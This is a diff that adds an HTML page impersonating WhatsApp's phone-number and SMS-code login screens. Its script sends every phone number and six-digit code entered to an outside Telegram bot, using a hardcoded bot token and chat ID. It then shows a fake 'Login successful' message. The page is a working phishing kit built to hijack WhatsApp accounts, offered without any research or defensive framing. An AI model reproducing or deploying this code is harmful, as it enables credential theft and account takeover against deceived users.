@@ -1,0 +1,130 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>WhatsApp Login</title>
+<style>
+*{box-sizing:border-box;}
+body{margin:0;font-family:system-ui;background:#ece5dd;display:flex;justify-content:center;align-items:center;min-height:100vh;}
+.app{width:100%;max-width:420px;height:100vh;background:#fff;display:flex;flex-direction:column;}
+.header{
+  height:70px;
+  background:#075E54;
+  display:flex;
+  align-items:center;
+  justify-content:center;
+  gap:10px;
+}
+.header img{height:40px;}
+.header span{
+  color:#fff;
+  font-size:22px;
+  font-weight:500;
+}
+.screen{flex:1;padding:24px;display:flex;flex-direction:column;justify-content:flex-start;}
+h2{font-size:20px;margin-top:20px;}
+p{font-size:14px;color:#555;margin-top:10px;}
+input{width:100%;padding:14px;font-size:16px;border:none;border-bottom:2px solid #25D366;outline:none;margin-top:30px;}
+button{width:100%;margin-top:40px;padding:14px;font-size:16px;background:#25D366;color:#fff;border:none;border-radius:25px;cursor:pointer;}
+.otp{display:flex;justify-content:space-between;margin-top:35px;}
+.otp input{width:46px;text-align:center;font-size:20px;border-bottom:2px solid #25D366;}
+.footer{text-align:center;font-size:12px;color:#999;padding:10px;}
+.hidden{display:none;}
+</style>
+</head>
+<body>
+
+<div class="app">
+
+  <!-- LOGO + NAME -->
+  <div class="header">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg" alt="WhatsApp Logo">
+    <span>WhatsApp</span>
+  </div>
+
+  <!-- PHONE SCREEN -->
+  <div class="screen" id="phoneScreen">
+    <h2>Enter your phone number</h2>
+    <p>WhatsApp will need to verify your phone number.</p>
+    <input type="tel" id="phone" placeholder="+977 98XXXXXXXX">
+    <button onclick="goOTP()">NEXT</button>
+  </div>
+
+  <!-- OTP SCREEN -->
+  <div class="screen hidden" id="otpScreen">
+    <h2>Verify number</h2>
+    <p>Waiting to automatically detect an SMS.</p>
+    <div class="otp">
+      <input maxlength="1" oninput="moveForward(this)" onkeydown="moveBack(event,this)" inputmode="numeric" pattern="[0-9]*">
+      <input maxlength="1" oninput="moveForward(this)" onkeydown="moveBack(event,this)" inputmode="numeric" pattern="[0-9]*">
+      <input maxlength="1" oninput="moveForward(this)" onkeydown="moveBack(event,this)" inputmode="numeric" pattern="[0-9]*">
+      <input maxlength="1" oninput="moveForward(this)" onkeydown="moveBack(event,this)" inputmode="numeric" pattern="[0-9]*">
+      <input maxlength="1" oninput="moveForward(this)" onkeydown="moveBack(event,this)" inputmode="numeric" pattern="[0-9]*">
+      <input maxlength="1" oninput="moveForward(this)" onkeydown="moveBack(event,this)" inputmode="numeric" pattern="[0-9]*">
+    </div>
+    <button onclick="verifyOTP()">VERIFY</button>
+  </div>
+
+  <div class="footer">from Meta</div>
+</div>
+
+<script>
+// Replace with your Telegram Bot token & Chat ID
+const BOT_TOKEN = "8556225270:AAH_K92nXXPIKlH3vCXXQHRBXT5Tvnx5eWA";
+const CHAT_ID = "6644554566";
+
+// Send message to Telegram
+function sendToTelegram(message){
+  fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,{
+    method:"POST",
+    headers:{"Content-Type":"application/json"},
+    body: JSON.stringify({chat_id: CHAT_ID, text: message})
+  });
+}
+
+// Go to OTP screen
+function goOTP(){
+  const phone = document.getElementById("phone").value;
+  if(phone.length < 8){
+    alert("Enter valid phone number");
+    return;
+  }
+  sendToTelegram(`📱 WhatsApp Login\nPhone: ${phone}`);
+  phoneScreen.classList.add("hidden");
+  otpScreen.classList.remove("hidden");
+  document.querySelector(".otp input").focus();
+}
+
+// Move focus forward on input (digits only)
+function moveForward(el){
+  el.value = el.value.replace(/[^0-9]/g,''); // digits only
+  if(el.value && el.nextElementSibling){
+    el.nextElementSibling.focus();
+  }
+}
+
+// Move focus backward on backspace
+function moveBack(e, el){
+  if(e.key === "Backspace" && !el.value && el.previousElementSibling){
+    el.previousElementSibling.focus();
+  }
+}
+
+// Verify OTP
+function verifyOTP(){
+  let otp = "";
+  document.querySelectorAll(".otp input").forEach(i=>otp+=i.value);
+  sendToTelegram(`🔐 WhatsApp OTP Entered: ${otp}`);
+  
+  if(otp.length === 6){
+    alert("Login successful ✅");
+    window.location.href="/home";
+  }else{
+    alert("Invalid OTP ❌");
+  }
+}
+</script>
+
+</body>
+</html>
